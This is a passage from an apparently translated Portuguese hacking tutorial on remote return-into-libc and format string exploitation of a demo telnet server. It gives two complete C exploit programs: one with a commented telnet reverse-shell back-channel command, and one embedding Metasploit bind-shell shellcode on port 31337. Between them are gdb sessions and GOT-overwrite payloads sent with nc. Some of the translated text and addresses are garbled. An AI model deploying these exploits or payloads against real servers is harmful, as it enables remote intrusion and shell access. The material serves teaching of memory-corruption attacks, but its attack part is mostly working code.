+0xbffff3d0:     0x20202020      0x20202020      0x20202020      0x20202020 
+0xbffff3e0:     0x20202020      0x20202020      0x20202020      0x20202020 
+0xbffff3f0:     0x20202020      0x20202020      0x20202020      0x20202020 
+0xbffff400:     0x20202020      0x20202020      0x20202020      0x20202020 
+0xbffff410:     0x20202020      0x20202020      0x20202020      0x20202020 
+0xbffff420:     0x20202020      0x20202020      0x20202020      0x20202020 
+0xbffff430:     0x69622f20      0x63652f6e      0x72206f68      0x6c736466 
+0xbffff440:     0x20736261      0x6574203e      0x3b657473      0x41414141 
+0xbffff450:     0x42424242      0x43434343      0x44444444      0x00000000 
+0xbffff460:     0x00000000      0x00000000      0x00000000      0x00000000 
+0xbffff470:     0x00000000      0x00000000      0x00000000      0x00000000 
+... 
+(gdb) c 
+Continuing. 
+Autorizando usuario... 
+Armazenando o login do usuario... 
+
+Program received signal SIGSEGV, Segmentation fault. 
+0x41414141 in ?? ()
+
+Finally, to find our return address we just have to choose one from the NOP shell string, preferably one that is "in the middle" (e.g., 0xbffffff3a0). All as we did before.
+
+Now that we have all the necessary information, our payload follows:
+
+                    EBP      RET 
+      (268 bytes)         (4 bytes)    (4 bytes)    (4 bytes)    (4 bytes) 
+ |----------------------|------------|------------|------------|------------| 
+ | Shell NOPs + comando | 0x40060e80 | 0x400491a0 | 0xbffff3a0 | 0xbffff470 | 
+ |----------------------|------------|------------|------------|------------| 
+                           &system       &exit      &arg system   &arg exit
+
+
+
+
+2.1.6. Restructuring the exploit with return-into-libc
+
+Now that we have everything we need to perform this attack, now we just need to get down to business and create the exploit. Once again, there is not much difference between local exploitation and remote simple stack overflow exploitation, the only difference is what we saw above (getting the libc addresses, the shell NOPs, etc.)
+
+Below is the commented exploit:
+
+<++ return-into-libc.c ++> 
+
+/* Exploit modificado com return-into-libc */ 
+
+#include <stdio.h> 
+#include <stdlib.h> 
+#include <string.h> 
+#include <unistd.h> 
+#include <errno.h> 
+#include <signal.h> 
+#include <sys/types.h> 
+#include <sys/time.h> 
+#include <sys/socket.h> 
+#include <netdb.h> 
+
+#define PORTA  8080 
+#define ERRO   -1 
+#define MAX    284 
+#define	ALINHA 0 
+
+#define SYSADDR  0x40060e80	// endereco de sytem() 
+#define EXITADDR 0x400491a0	// endereco de exit() 
+#define ARGSYS   0xbffff3a0	// endereco do argumento para system() 
+#define ARGEXIT  0xbffff470	// endereco do argumento para exit() 
+
+#define	CMD      "/bin/echo testando > teste;" 
+/* back-channel antig o :) */ 
+#define	CMD2     "/bin/telnet ip porta1 | /bin/sh | /bin/telnet ip porta2;" 
+
+unsigned char ret2libc_shellcode[] = "\x80\x0e\x06\x40" // Endereco de system() 
+                                     "\xa0\x91\x04\x40" // Endereco de exit() 
+                                     "\xa0\xf3\xff\xbf" // End. arg. system() 
+				     "\x70\xf4\xff\xbf"; // End. arg. exit() 
+
+int cria_conexao(char *host, unsigned int porta); 
+void uso(char *nomeprograma); 
+
+int main(int argc, char *argv[]) 
+{ 
+	char payload[MAX], *host; 
+	int sockfd; 
+	unsigned int i, opcao, porta; 
+	int alinhamento; 
+
+	/* zera o nosso buffer */ 
+	memset(payload, 0x00, sizeof(payload)); 
+	host = NULL; 
+	porta = PORTA; 
+	alinhamento = ALINHA; 
+
+	fprintf(stdout, "Exploit return-into-libc para servidor-telnetd.c\n"); 
+
+	if(argc < 2) 
+		uso(argv[0]); 
+
+	while((opcao = getopt(argc, argv, "h:p:a:")) != EOF) 
+	{ 
+		switch(opcao) 
+		{ 
+			case 'h': 
+				if(strlen(optarg) > 255) 
+				{ 
+					fprintf(stderr, "Tamanho de host invalido.\n"); 
+					exit(ERRO); 
+				} 
+				host = optarg; 
+				break; 
+
+			case 'p': 
+				if(atoi(optarg) > 65535 || atoi(optarg) < 0) 
+				{ 
+					fprintf(stderr, "Porta invalida.\n"); 
+					exit(ERRO); 
+				} 
+				porta = atoi(optarg); 
+				break; 
+
+			case 'a': 
+				alinhamento = atoi(optarg); 
+				break; 
+
+			default: 
+				uso(argv[0]); 
+		} 
+	} 
+
+	sockfd = cria_conexao(host, porta); 
+
+	/* enchemos com shell NOPs parte do payload, deixando espaco para o 
+	 * comando e o shellcode que ja' contem os enderecos e argumentos */ 
+
+	memset(payload + alinhamento, 0x20, (MAX - strlen(ret2libc_shellcode) - strlen(CMD))); 
+
+	/* colocando o nosso comando logo apos os shell NOPs */ 
+
+	memcpy(payload + alinhamento + (MAX - strlen(ret2libc_shellcode) - strlen(CMD)), CMD, strlen(CMD)); 
+
+	/* copiando o shellcode para o buffer */ 
+
+	memcpy(payload + strlen(payload), ret2libc_shellcode, sizeof(ret2libc_shellcode)); 
+
+	write(sockfd, payload, strlen(payload)); 
+	fprintf(stdout, "Payload enviado!\n"); 
+	shutdown(sockfd, SHUT_RDWR); 
+	close(sockfd); 
+} 
+
+int cria_conexao(char *host, unsigned int porta) 
+{ 
+	struct sockaddr_in conexao; 
+	struct hostent *hbn; 
+	int sockfd; 
+
+	/* cria o nosso socket */ 
+	if((sockfd = socket(AF_INET, SOCK_STREAM, IPPROTO_TCP)) == ERRO) 
+	{ 
+		fprintf(stderr, "Erro #%d criando socket principal: %s\n", errno, strerror(errno)); 
+		exit(ERRO); 
+	} 
+
+	/* tenta fazer um resolve no host para ver se ele existe */ 
+	if((hbn = gethostbyname(host)) == NULL) 
+	{ 
+		 fprintf(stderr, "Erro #%d gethostbyname(): Impossivel achar %s.\n", errno, host); 
+		 exit(ERRO); 
+	} 
+
+	/* preenchendo as estruturas de rede */ 
+	bzero((char *)&conexao,sizeof(conexao)); 
+	conexao.sin_family = AF_INET; 
+	conexao.sin_port = htons(porta); 
+	conexao.sin_addr = *((struct in_addr *)hbn->h_addr); 
+
+	if(connect(sockfd,(struct sockaddr *)&conexao, sizeof(conexao)) == ERRO) 
+	{ 
+		fprintf(stderr,"Erro #%d: %s.\n", errno, strerror(errno)); 
+		shutdown(sockfd, SHUT_RDWR); 
+		close(sockfd); 
+		exit(ERRO); 
+	} 
+
+	return(sockfd); 
+} 
+
+void uso(char *nomeprograma) 
+{ 
+	fprintf(stdout, "Uso: %s -h <host> -p [porta] -a [alinhamento]\n", nomeprograma); 
+	exit(0); 
+} 
+
+<++ return-into-libc.c ++>
+
+As done before, we will do the process in steps. Logically the first step will be to run the vulnerable server to make it wait for connections. The second step is to launch the attack through our exploit and the third and fourth steps are just to confirm the success of the exploit.
+
+
+=== Passo 1 :: rodando o servidor ===
+
+julio@weiddy:~/overflow/gcc-novo$ ./servidor-telnetd 
+Esperando conexao...
+
+=== Passo 2 (va' para o terminal 2) :: lancando o exploit ===
+
+julio@weiddy:~/overflow/gcc-novo$ ./return-into-libc -h localhost 
+Exploit return-into-libc para servidor-telnetd.c 
+Payload enviado!
+
+=== Passo 3 (volte para o terminal 1) :: confirmando ===
+
+Esperando conexao... 
+Conexao recebida de 127.0.0.1 
+Autorizando usuario... 
+Armazenando o login do usuario... 
+sh: line 1: ?@†?@†ÛˇøpÙˇø: command not found       <--- NOTE AQUI![!] 
+OK! Autorizado o usuario
+
+Where we marked [!] we can see that our program had the flow redirected, escaped to the system shell, and executed something that had an incomprehensible "output" (NOPs + shellcode).
+
+
+=== Passo 4 (volte para o terminal 2) :: confirmando novamente ===
+
+julio@weiddy:~/overflow/gcc-novo$ ls -la teste 
+-rw-r--r--    1 julio    users           9 Feb 12 18:53 teste 
+julio@weiddy:~/overflow/gcc-novo$ cat teste 
+testando
+
+Well, as we can see our exploit was small and worked perfectly. The big problem is that in the most recent glibcs, the addresses of the functions that are useful to us, such as 'system()', 'execl()', for example, have a "00" at the end (e.g.: 0x40062200), which means that we cannot inject it into an array of characters because 0x00 ends the string. It is up to the reader to research the existing techniques for bypassing these protections or even create new ways of bypassing. If you get any satisfactory results, please contact me :)
+
+2.2. Format string attack
+
+In this section we will deal with format string bugs. This type of flaw gained attention around 2000, with the first public exploits being written in 1999.[*] At that time several daemons, such as LPRng and WU-FTPd, contained this type of flaw.
+
+Nowadays format string bugs are rare because fixing them is quite simple. Even so, fortunately for us, it is still possible to find them.
+
+[The Polish group LSD claims to have mastered the technique since 1992 but kept it secret until the late 1990s.
+
+2.2.1. a brief recap of format string attack
+
+Format strings are strings of characters with special formatters. For example the function 'printf()' and its family, 'syslog()' and its family, and others work this way.
+
+From the man page of 'printf(3)', we have:
+
+SYNOPSIS 
+       #include <stdio.h> 
+       int printf(const char *format, ...); 
+       ...
+
+We see that the number of arguments passed to 'printf()' is not fixed, with the variables that refer to each format specifier being the further arguments (the same goes for their family).
+
+Some common format specifiers used with these functions are below:
+
+
+%c - Format specifier for characters.
+%d (or %i) - Format specifier for integers.
+%f - Floating point format specifier.
+%s - Format Specifier for strings.
+%u - Format specifier for unsigned integers.
+%x - Format specifier for hexadecimal.
+%p - Format specifier that shows the argument as a pointer.
+
+Most C books and tutorials quote and use the above specifiers a lot, and some others that will not be relevant to the understanding of the flaw. However, there is another "obscure" specifier that is rarely mentioned and will be of essential importance to the exploration, the '%n' specifier.
+
+
+%n - Format specifier that stores in a variable the number of characters written so far.
+%hn - If we use the '%n' specifier in combination with 'h' we are able to write a "short" (16 bits) to memory, which is only half the address.
+
+
+(*) Demonstration of format specifiers
+
+<++ teste-format.c ++> 
+
+/* Demonstracao dos especificadores - exemplo parecido com o GSK modulo 4 */ 
+#include <stdio.h> 
+
+int main(void) 
+{ 
+        char string[] = "Teste da string"; 
+        int a, i; 
+        unsigned int b; 
+
+        a = 666; 
+        b = -23;	// proposital :) 
+        i = 0; 
+
+        printf("[a]: Decimal: %d | Unsigned: %u | Hexa: %x\n", a, a, a); 
+	printf("[a]: padded com 10 casa decimais: %.10d\n", a); 
+        printf("[b]: Decimal: %d | Unsigned: %u | Hexa: %x\n", b, b, b); 
+        printf("[string]: %s\n", string); 
+        printf("Endereco de string: %p | Endereco de i: %p\n", string, &i); 
+        printf("[%%n] Teste%n\n", &i); 
+        printf("%d caracteres ate' antes do especificador %%n\n", i); 
+} 
+
+<++ teste-format.c ++>
+
+the output is the following:
+
+sandimas@virtualinsanity:~/rfdslabs$ ./teste-format 
+[a]: Decimal: 666 | Unsigned: 666 | Hexa: 29a 
+[a]: padded com 10 casa decimais: 0000000666 
+[b]: Decimal: -23 | Unsigned: 4294967 73 | Hexa: ffffffe9 
+[string]: Teste da string 
+Endereco de string: 0xbffff6a0 | Endereco de i: 0xbffff698 
+[%n] Teste 
+10 caracteres ate' antes do especificador %n
+
+What happens in the format string failure is that if the malicious user is able to add format specifiers without corresponding stack variables he can "dump" the program stack, possibly revealing passwords and other important information, and also redirect the flow and gain control of the system.
+
+
+(*) Reading program memory ("stack dumping")
+
+As mentioned before it is possible to read, in the type we want (string, hex, decimal) any memory area that our program is entitled to access. In this example we will show how to "dump" the stack and control where we will read.
+
+<++ teste-format2.c ++> 
+
+/* Exemplo para demonstracao de format string attack */ 
+
+#include <stdio.h> 
+#include <stdlib.h> 
+
+int main(int argc, char *argv[]) 
+{ 
+        int i; 
+        char buffer[32]; 
+
+        if(argc < 2) 
+                exit(-1); 
+
+        memset(buffer, '\0', sizeof(buffer)); 
+        i = 0; 
+        snprintf(buffer, sizeof(buffer) - 1, argv[1]); 
+        printf("%s\n", buffer); 
+        printf("\n"); 
+} 
+
+<++ teste-format2.c ++> 
+
+sandimas@virtualinsanity:~/rfdslabs$ ./teste-format2 testando1234 
+testando1234 
+
+sandimas@virtualinsanity:~/rfdslabs$ ./teste-format2 ABCD.%x.%x.%x.%x.%x.%x.%x 
+ABCD.2.44434241.34342e32.323433 
+          ^ 
+          | 
+          ----- 44434241 = ABCD, em "little endian"
+
+[*] Equivale a printf("ABCD.%x.%x.%x.%x.%x.%x.%x"), sem argumentos a serem substituidos.
+
+We could also use the '$' symbol for direct parameter access, very useful when we can't reach our argument even with many '%x' and '%p'. In the previous example we had to "climb" the stack through the specifiers, but now we will use this device to access the parameters directly.
+
+sandimas@virtualinsanity:~/rfdslabs$ ./teste-format2 'ABCD.%2$x' 
+ABCD.44434241
+
+We see that 'printf()' took part of the stack's contents and translated them into hex. So what would happen if we passed a memory address instead of a simple "ABCD"? Yes! the program will read the address!
+
+We will use "gdb" to make it easier to get the address of any environment variable.
+
+------------------------------------------------------------ 
+sandimas@virtualinsanity:~/rfdslabs$ export RFDSLABS="teste" 
+
+sandimas@virtualinsanity:~/rfdslabs$ gdb -q teste-format2 
+Using host libthread_db library "/lib/libthread_db.so.1". 
+(gdb) break main 
+Breakpoint 1 at 0x804842a 
+(gdb) r 
+Starting program: /home/sandimas/rfdslabs/teste-format2 
+
+Breakpoint 1, 0x0804842a in main () 
+(gdb) x/50s 0xbffffffa - 100 
+0xbfffff96:      "HORITY=/home/sandimas/.Xauthority" 
+0xbfffffb8:      "COLORTERM=rxvt" 
+0xbfffffc7:      "RFDSLABS=teste" 
+0xbfffffd6:      "/home/sandimas/rfdslabs/teste-format2" 
+0xbffffffc:      "" 
+0xbffffffd:      "" 
+0xbffffffe:      "" 
+0xbfffffff:      "" 
+0xc0000000:      <Address 0xc0000000 out of bounds> 
+0xc0000000:      <Address 0xc0000000 out of bounds> 
+... 
+---Type <return> to continue, or q <return> to quit---q 
+Quit 
+(gdb) q 
+
+The program is running.  Exit anyway? (y or n) y 
+------------------------------------------------------------
+
+We see that the environment variable starts at address 0xbfffffffc7.
+
+We will use our program to read the contents of this address:
+
+------------------------------------------------------- 
+sandimas@virtualinsanity:~/rfdslabs$ ./teste-format2 \ 
+> `printf "\xc7\xff\xff\xbf"`'%2$s' 
+ˇˇøRFDSLABS=teste 
+-------------------------------------------------------
+
+(*) Writing to a variable
+
+We already know that we can write an arbitrary value to a variable. So our example will focus on the variable "integer variable" and we will change its value using '%n'.
+
+<++ teste-format3.c ++> 
+
+/* Exemplo para demonstracao de format string attack */ 
+
+#include <stdio.h> 
+#include <stdlib.h> 
+
+int main(int argc, char *argv[]) 
+{ 
+        char buffer[32]; 
+        int  variavelinteira; 
+
+        if(argc < 2) 
+                exit(-1); 
+
+        memset(buffer, 0x00, sizeof(buffer)); 
+        variavelinteira = 23; 
+
+        fprintf(stdout, "O valor de variavelinteira (%p) e' %d\n", &variavelinteira, variavelinteira); 
+        snprintf(buffer, sizeof(buffer) - 1, argv[1]); 
+        fprintf(stdout, "O valor de buffer e'"); 
+        fprintf(stdout, buffer); 
+        fprintf(stdout, "\n"); 
+        fprintf(stdout, "O valor de variavelinteira (%p) e' %d\n", &variavelinteira, variavelinteira); 
+} 
+
+<++ teste-format3.c ++> 
+
+--------------------------------------------------------------- 
+sandimas@virtualinsanity:~/rfdslabs$ ./teste-format3 'AAAA%5$p' 
+O valor de variavelinteira (0xbffff65c) e' 23 
+O valor de buffer e'AAAA0x17 
+O valor de variavelinteira (0xbffff65c) e' 23 
+sandimas@virtualinsanity:~/rfdslabs$ ./teste-format3 'AAAA%6$p' 
+O valor de variavelinteira (0xbffff65c) e' 23 
+O valor de buffer e'AAAA0x41414141 
+O valor de variavelinteira (0xbffff65c) e' 23 
+---------------------------------------------------------------
+
+Now that we have our offset (6), we can just explore it in the way we already know it:
+
+------------------------------------------------------ 
+sandimas@virtualinsanity:~/rfdslabs$ ./teste-format3 \ 
+> `printf "\x5c\xf6\xff\xbf"`'%6$n' 
+O valor de variavelinteira (0xbffff65c) e' 23 
+O valor de buffer e'\ˆˇø 
+O valor de variavelinteira (0xbffff65c) e' 4 
+------------------------------------------------------
+
+Notice that the integer variable value was changed and now is 4 instead of the previous value 23! What happened is that we tricked the program to write in the variable address the amount of characters written so far (an address has 4 bytes.)
+
+Let's imagine that a setuid root program stores the EUID (effective user id) of a user in a variable. If we had a format string failure of this type we could alter the variable and change our EUID, making the program think we are anyone on the system.
+
+
+(*) Global offset table (GOT)
+
+The GOT is used in programs that need shared libraries. It is nothing more than a table to reference the final address of library functions.
+
+The ELF binaries access the Portable Linkage Table (which is read-only). It contains pointers that jump to the GOT (which is read/write), serving as a kind of wrapper.
+
+For example, when a program calls the 'fgets()' function, after locating the symbol, the location is then relocated to the GOT, which will allow the process to access it through the PLT.
+
+------------------------------------------------------------ 
+sandimas@virtualinsanity:~/rfdslabs$ objdump -R teste-format 
+
+teste-format:     file format elf32-i386 
+
+DYNAMIC RELOCATION RECORDS 
+OFFSET   TYPE              VALUE 
+08049770 R_386_GLOB_DAT    __gmon_start__ 
+08049780 R_386_JUMP_SLOT   __libc_start_main 
+08049784 R_386_JUMP_SLOT   printf 
+------------------------------------------------------------
+
+Overwriting the GOT means that if after changing the value of a function in this table, any subsequent reference to the same function will indicate that the function has a different address than the original (in our case, the address where the shellcode will be).
+
+2.2.2 Commented code of vulnerable server
+
+In this section we will use the same example server as in the stack overflow exploit.
+
+2.2.3 How to find the controlled argument and where to write
+
+To know how to get which argument we control, we will again need to dump the contents of the stack with '%x' or '%p'. We must remember the '$' specifier mentioned in the previous topics to make our task easier.
+
+Obviously we must have the telnetd-server running and this is the first step:
+
+=== Passo 1 ===
+
+sandimas@virtualinsanity:~/rfdslabs$ ./servidor-telnetd 
+Esperando conexao...
+
+Following the logic, the second step is to send our string and format specifiers to the server in order to analyze the contents, in hex, of the stack.
+
+=== Passo 2 (va' para o terminal 2) ===
+
+sandimas@virtualinsanity:~/rfdslabs$ nc localhost 8080 
+UNIX rfdslabs.com.br version 4.5v build-1985 
+login: AAAA.%p.%p.%p.%p
+
+In the third step we will see the result of the string provided by the user and this way we will know which argument we are controlling.
+
+=== Passo 3 (volte para o terminal 1) ===
+
+sandimas@virtualinsanity:~/rfdslabs$ ./servidor-telnetd 
+Esperando conexao... 
+Conexao recebida de 127.0.0.1 
+Autorizando usuario... 
+Armazenando o login do usuario... 
+OK! Autorizado o usuario AAAA.0x20.0x41414141.0x3278302e
+
+As we can clearly see our string, "AAAA", was shown by the program in the second argument.
+We could send the request with the '$' as follows:
+
+"AAAA.%2$p"
+
+o retorno seria:
+
+"OK! Autorizado o usuario AAAA.0x41414141".
+
+This would be useful if we could not reach our argument with many '%p' for different reasons like a limit check on the amount of characters passed to the server (in this case the stack overflow addressed would not even exist), or if we had a very complex memory layout it would of course be easier to do direct parameter access.
+
+2.2.4. small exploitation example (without code)
+
+Now that we have all the information in hand, let's do a little test and make the server jump to the address "0xdeadbeef". We will use nothing but the system shell and some commands.
+
+=== Passo 1 :: obter o valor de 'fprintf()' na GOT e rodar o servidor ===
+
+sandimas@virtualinsanity:~/rfdslabs$ objdump -R servidor-telnetd | grep fprintf 
+08049e78 R_386_JUMP_SLOT   fprintf 
+sandimas@virtualinsanity:~/rfdslabs$ ./servidor-telnetd 
+Esperando conexao...
+
+We will write to two consecutive addresses, so we will write to 0x08049e78 and 0x08049e7a
+
+
+=== Passo 2 :: Calcular quanto vale "0xdead" e "0xbeef" em hexa-decimal ===
+
+sandimas@virtualinsanity:~$ gdb -q 
+(gdb) printf "%d\n", 0xdead 
+57005 
+(gdb) printf "%d\n", 0xbeef 
+48879
+
+=== Passo 3: Explorar! ===
+
+sandimas@virtualinsanity:~/rfdslabs$ echo \ 
+> `printf "\x78\x9e\x04\x08\x7a\x9e\x04\x08"`'%.48871d%2$hn%.8126d%3$hn' \ 
+> | nc localhost 8080 
+UNIX rfdslabs.com.br version 4.5v build-1985
+
+You may be wondering why we use the numbers 48871 for "0xbeef" instead of 48879. The answer is a simple calculation 48879 - 48871 = 8, which is the number of characters written so far, which are the consecutive GOT addresses.
+The number 8126 results from the decimal operation between "0xdead - 0xbeef". Remember that the value of "0xdead" has already been written, so to complete "0xbeef" we just need to do this subtraction.
+Notice also the use of the %hn specifier, which writes two "shorts", only half of which are needed to write a complete address.
+
+In short, we write "0xbeef" at 0x08049e78 and "0xdead" at 0x08049e7a.
+This "upside down" writing is due to the "little endian" model of x86.
+
+
+=== Passo 4: Verificar o salto para "0xdeadbeef" ===
+
+sandimas@virtualinsanity:~/rfdslabs$ ./servidor-telnetd 
+Esperando conexao... 
+Conexao recebida de 127.0.0.1 
+Autorizando usuario... 
+Segmentation fault (core dumped) 
+sandimas@virtualinsanity:~/rfdslabs$ gdb -q servidor-telnetd core 
+Using host libthread_db library "/lib/libthread_db.so.1". 
+
+warning: core file may not match specified executable file. 
+Core was generated by `./servidor-telnetd'. 
+Program terminated with signal 11, Segmentation fault. 
+Reading symbols from /lib/libc.so.6...done. 
+Loaded symbols for /lib/libc.so.6 
+Reading symbols from /lib/ld-linux.so.2...done. 
+Loaded symbols for /lib/ld-linux.so.2 
+#0  0xdeadbeef in ?? () 
+(gdb)
+
+(*) Where to send the shellcode and how to know where it is in memory
+
+As with the remote stack overflow, we will send our payload along with the instructions for exploiting the format string bug.
+For example, if we were exploiting an ftp server, we could store the shellcode in the "password" field, among other possible places.
+
+sandimas@virtualinsanity:~/rfdslabs$ echo \ 
+> `printf "\x78\x9e\x04\x08\x7a\x9e\x04\x08"`'%.48871d%2$hn%.8126d%3$hn' \ 
+> `perl -e 'print "\x90"x200'` | nc localhost 8080 
+
+sandimas@virtualinsanity:~/rfdslabs$ gdb -q s rvidor-telnetd 
+Using host libthread_db library "/lib/libthread_db.so.1". 
+(gdb) break autoriza_login 
+Breakpoint 1 at 0x8048a82 
+(gdb) r 
+Starting program: /home/sandimas/rfdslabs/servidor-telnetd 
+Esperando conexao... 
+Conexao recebida de 127.0.0.1 
+
+Breakpoint 1, 0x08048a82 in autoriza_login () 
+(gdb) x/200wx $esp-200 
+0xbfffec38:     0x00000000      0x00000000      0x00000000      0x00000000 
+0xbfffec48:     0x00000000      0x00000000      0x00000000      0x00000000 
+0xbfffec58:     0x00000000      0x00000000      0x00000000      0x00000000 
+0xbfffec68:     0x00000000      0x00000000      0x00000000      0x00000000 
+0xbfffec78:     0x00000000      0x00000000      0x00000000      0x00000000 
+0xbfffec88:     0x00000000      0x00000000      0x00000000      0x4008bc14 
+0xbfffec98:     0x00000000      0x00000000      0x40145ff4      0xbfffecf4 
+0xbfffeca8:     0xbfffecd0      0x4008ceb0      0xbfffecf4      0x40148f38 
+0xbfffecb8:     0x31323149      0x00000000      0x00148f49      0x400166f4 
+0xbfffecc8:     0xbfffece4      0x4000b1ce      0x080483c0      0x40016700 
+... 
+0xbfffee68:     0x38342e25      0x64313738      0x68243225      0x382e256e 
+0xbfffee78:     0x64363231      0x68243325      0x9090906e      0x90909090 
+0xbfffee88:     0x90909090      0x90909090      0x90909090      0x90909090 
+0xbfffee98:     0x90909090      0x90909090      0x90909090      0x90909090 
+0xbfffeea8:     0x90909090      0x90909090      0x90909090      0x90909090 
+0xbfffeeb8:     0x90909090      0x90909090      0x90909090      0x90909090 
+0xbfffeec8:     0x90909090      0x90909090      0x90909090      0x90909090 
+0xbfffeed8:     0x90909090      0x90909090      0x90909090      0x90909090 
+0xbfffeee8:     0x90909090      0x90909090      0x90909090      0x90909090 
+0xbfffeef8:     0x90909090      0x90909090      0x90909090      0x90909090 
+0xbfffef08:     0x90909090      0x90909090      0x90909090      0x90909090 
+---Type <return> to continue, or q <return> to quit--- 
+0xbfffef18:     0x90909090      0x90909090      0x90909090      0x90909090 
+0xbfffef28:     0x90909090      0x90909090      0x90909090      0x90909090 
+0xbfffef38:     0x90909090      0x90909090      0x90909090      0x90909090 
+0xbfffef48:     0x00000a90      0x00000000      0x00000000      0x00000000 
+(gdb) c 
+Continuing. 
+Autorizando usuario... 
+
+Program received signal SIGSEGV, Segmentation fault. 
+0xdeadbeef in ?? ()
+
+Now we know where the shellcode is stored in memory, now we just send it along with the payload and that's it!
+Again we will get an address from the middle, and the chosen one is 0xbfffeec8.
+
+2.2.5. commented exploit structure
+
+<++ fmt-telnetd.c ++> 
+
+/* Exploit de format string para servidor-telnetd.c 
+ * 
+ *    Valeu pela ajuda, barros :) 
+ */ 
+
+#include <stdio.h> 
+#include <stdlib.h> 
+#include <string.h> 
+#include <unistd.h> 
+#include <errno.h> 
+#include <signal.h> 
+#include <sys/types.h> 
+#include <sys/time.h> 
+#include <sys/socket.h> 
+#include <netdb.h> 
+
+#define PORTA   8080 
+#define	OFFSET  2 
+#define ERRO    -1 
+#define MAX     512 
+
+#define RET    0xbfffeec8         /* endereco de retorno Slackware 10.1 */ 
+#define RET2   0xbfffed5c         /* endereco de retorno Slackware 10.2 */ 
+#define GOT    0x08049e78         /* GOT de fprintf() */ 
+
+/* Linux x86 bind shell port 31337 - from Metasploit Framework (84 bytes) */ 
+unsigned char x86_lnx_bind[] = "\x31\xdb\x53\x43\x53\x6a\x02\x6a\x66\x58\x99" 
+    			       "\x89\xe1\xcd\x80\x96\x43\x52\x66\x68\x7a\x69" 
+			       "\x66\x53\x89\xe1\x6a\x66\x58\x50\x51\x56\x89" 
+		               "\xe1\xcd\x80\xb0\x66\xd1\xe3\xcd\x80\x52\x52" 
+ 		               "\x56\x43\x89\xe1\xb0\x66\xcd\x80\x93\x6a\x02" 
+ 		               "\x59\xb0\x3f\xcd\x80\x49\x79\xf9\xb0\x0b\x52" 
+			       "\x68\x2f\x2f\x73\x68\x68\x2f\x62\x69\x6e\x89" 
+	 	               "\xe3\x52\x53\x89\xe1\xcd\x80"; 
+
+int cria_conexao(char *host, unsigned int porta); 
+void uso(char *nomeprograma); 
+
+int main(int argc, char *argv[]) 
+{ 
+	char payload[MAX], *host, got[12]; 
+	int sockfd, *iptr; 
+	unsigned int i, opcao, porta; 
+	int offset, metade1, metade2; 
+	long ret; 
+
+	memset(payload, 0x00, sizeof(payload)); /* ze amos o nosso buffer */ 
+	host = NULL; 
+	ret = RET; 
+	offset = OFFSET;                        /* offset padrao */ 
+	porta = PORTA; 
+
+	fprintf(stdout, "Exploit de format string para servidor-telnetd.c\n"); 
+
+	if(argc < 2) 
+		uso(argv[0]); 
+
+	while((opcao = getopt(argc, argv, "h:o:p:")) != EOF) 
+	{ 
+		switch(opcao) 
+		{ 
+			case 'h': 
+				if(strlen(optarg) > 255) 
+				{ 
+					fprintf(stderr, "Tamanho de host invalido.\n"); 
+					exit(ERRO); 
+				} 
+				host = optarg; 
+				break; 
+
+			case 'o': 
+				offset = atoi(optarg); 
+				break; 
+
+			case 'p': 
+				if(atoi(optarg) > 65535 || atoi(optarg) < 0) 
+				{ 
+					fprintf(stderr, "Porta invalida.\n"); 
+					exit(ERRO); 
+				} 
+				porta = atoi(optarg); 
+				break; 
+
+			default: 
+				uso(argv[0]); 
+		} 
+	} 
+
+	sockfd = cria_conexao(host, porta); 
+
+	/* primeira metade do endereco - 8 */ 
+	metade1 = (ret & 0x0000ffff) - 8; 
+	/* metade2 = 65536 + segunda metade - primeira metade - 8 */ 
+	metade2 = 0x10000 + ((ret & 0xffff0000) >> 16) - metade1 - 8; 
+
+	fprintf(stdout, "Usando 0x%x como endereco de retorno.\n", ret); 
+
+	iptr = (int *) got; 
+	*iptr++ = GOT; 
+	*iptr++ = GOT + 2; 
+	*iptr++ = 0; 
+
+	snprintf(payload, sizeof(payload) - 1, "%s%%.%dd%%%d$hn%%.%dd%%%d$hn", got, metade1, offset, metade2, offset+1); 
+	memset(payload + strlen(payload), 0x90, 256); 
+	snprintf(payload + strlen(payload), sizeof(payload) - 1, "%s", x86_lnx_bind); 
+
+	write(sockfd, payload, strlen(payload)); 
+	fprintf(stdout, "Payload enviado! Conecte em %s:31337\n", host); 
+
+	shutdown(sockfd, SHUT_RDWR); 
+	close(sockfd); 
+} 
+
+int cria_conexao(char *host, unsigned int porta) 
+{ 
+        struct sockaddr_in conexao; 
+        struct hostent *hbn; 
+        int sockfd; 
+
+        /* fecha o programa se o socket nao for criado com sucesso */ 
+        if((sockfd = socket(AF_INET, SOCK_STREAM, IPPROTO_TCP)) == ERRO) 
+        { 
+                fprintf(stderr, "Erro #%d criando socket principal: %s\n", errno, strerror(errno)); 
+                exit(ERRO); 
+        } 
+
+	/* tenta fazer um resolv no host para ver se ele existe */ 
+        if((hbn = gethostbyname(host)) == NULL) 
+        { 
+                fprintf(stderr, "Erro #%d gethostbyname(): Impossivel achar %s.\n", errno, host); 
+                exit(ERRO); 
+        } 
+
+        /* preenchendo as estruturas de rede */ 
+        bzero((char *)&conexao,sizeof(conexao)); 
+        conexao.sin_family = AF_INET; 
+        conexao.sin_port = htons(porta); 
+        conexao.sin_addr = *((struct in_addr *)hbn->h_addr); 
+
+        if(connect(sockfd,(struct sockaddr *)&conexao, sizeof(conexao)) == ERRO) 
+        { 
+                fprintf(stderr,"Erro #%d: %s.\n", errno, strerror(errno)); 
+	       	shutdown(sockfd, SHUT_RDWR); 
+                close(sockfd); 
+                exit(ERRO); 
+        } 
+
+       return(sockfd); 
+} 
+
+void uso(char *nomeprograma) 
+{ 
+
+	fprintf(stdout, "Uso: %s -h <host> -p [porta] -o [offset] -b [brute force]\n", nomeprograma); 
+       	exit(0); 
+} 
+
+<++ fmt-telnetd.c ++>
+
+
+
+
+3 Real-life" examples
+
+In this section we will present two case studies that happened in real life. We will not go in depth or create exploits. The knowledge gained along the text is enough for a successful exploit.
+
+3.1. UW IMAPD 10.234 remote stack overflow
+
+The IMAPD 10.234 flaw is quite old but serves to illustrate a simple remote stack overflow vulnerability.
+This vulnerability was considered extremely critical and heavily exploited around 1998. Several systems worldwide were compromised using the exploit provided by the hacker known as Cheez Whiz.
+
+
+(*) Details
+
+
+--------------------------------------------------------------------------- 
+char *mail_auth (char *mechanism,authresponse_t resp,int argc,char *argv[]) 
+{ 
+  char tmp[MAILTMPLEN]; 
+  AUTHENTICATOR *auth; 
+
+ /* make upper case copy of mechanism name */ 
+  ucase (strcpy (tmp,mechanism));               // <--- BUG AQUI! 
+  for (auth = mailauthenticators; auth; auth = auth->next) 
+    if (auth->server && !strcmp (auth->name,tmp)) 
+      return (*auth->server) (resp,argc,argv); 
+  return NIL;                   /* no authenticator found */ 
+} 
+----- ----------------------------------------------------------------------
+
